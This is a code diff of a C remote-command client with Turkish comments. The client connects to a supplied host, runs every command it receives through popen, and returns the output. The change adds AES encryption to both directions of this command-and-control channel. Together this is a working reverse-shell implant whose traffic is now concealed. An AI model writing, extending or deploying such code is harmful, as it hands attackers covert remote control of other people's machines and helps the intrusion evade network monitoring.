@@ -61,10 +61,19 @@ int start_client(const char *host, uint16_t port)
 
     while (1) {
 
-        sttus = net_recv_message(conn.socket_fd, cmd_buffer, sizeof(cmd_buffer), &recv_len);
-        if(sttus != NET_SUCCESS){
+       /* Şifreli komutu al */
+        uint8_t enc_recv[BUFFER_SIZE + 48];
+        sttus = net_recv_message(conn.socket_fd, enc_recv, sizeof(enc_recv), &recv_len);
+        if (sttus != NET_SUCCESS) {
             break;
         }
+        /* AES ile çöz */
+        size_t plain_len;
+        if (crypto_aes_decrypt(crypto.aes_key, enc_recv, recv_len,
+                               (uint8_t *)cmd_buffer, &plain_len) != 0) {
+            break;
+        }
+
         FILE* fp = popen(cmd_buffer, "r");
         if (!fp) {
             snprintf(out_buffer, sizeof(out_buffer), "Komut calistirilamadi: %s", cmd_buffer);
@@ -74,13 +83,17 @@ int start_client(const char *host, uint16_t port)
             pclose(fp);
         }
           
-        net_send_message(conn.socket_fd, out_buffer, strlen(out_buffer)+1);
-
-      
-
+       /* Sonucu AES ile şifrele ve gönder */
+        uint8_t enc_send[CMD_OUTPUT_SIZE + 48];
+        size_t enc_send_len;
+        crypto_aes_encrypt(crypto.aes_key, (const uint8_t *)out_buffer,
+                           strlen(out_buffer) + 1, enc_send, &enc_send_len);
+        net_send_message(conn.socket_fd, enc_send, (uint32_t)enc_send_len);
     }
+        crypto_cleanup();
 
     /* 3. Temizlik */
     net_close_connection(&conn);
     return 0;
 }
+
